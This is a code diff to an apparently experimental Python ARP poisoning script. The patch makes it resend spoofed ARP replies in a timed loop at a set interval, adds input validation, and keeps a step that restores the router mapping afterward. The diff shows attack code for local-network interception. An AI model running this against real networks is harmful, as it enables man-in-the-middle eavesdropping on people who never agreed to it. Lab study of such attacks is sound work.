@@ -109,7 +109,8 @@ def build_restoration_reply(router_ip, victim_ip, router_mac, interface=None):
     return packet
 
 def run_arp_experiment(
-    router_ip, victim_ip, interface=None, duration=2, advertised_mac=None
+    router_ip, victim_ip, interface=None, duration=2,
+    advertised_mac=None, interval=1
 ):
     """
     Run a short ARP poisoning experiment and attempt restoration
@@ -117,6 +118,9 @@ def run_arp_experiment(
     """
     if interface is None:
         interface = conf.iface
+
+    if duration <= 0 or interval <= 0:
+        raise ValueError("Duration and interval must be positive")
 
     # Discover the legitimate router MAC before poisoning.
     router_mac = resolve_mac(router_ip, interface)
@@ -135,11 +139,18 @@ def run_arp_experiment(
         router_ip, victim_ip, router_mac, interface
     )
 
-    try:
-        send_arp_reply(poison_packet, interface)
-        print("Poisoning packet sent")
 
-        time.sleep(duration)
+    try:
+        end_time = time.monotonic() + duration
+
+        while time.monotonic() < end_time:
+            send_arp_reply(poison_packet, interface)
+            print("Poisoning packet sent")
+
+            remaining = end_time - time.monotonic()
+
+            if remaining > 0:
+                time.sleep(min(interval, remaining))
 
     finally:
         send_arp_reply(restore_packet, interface)
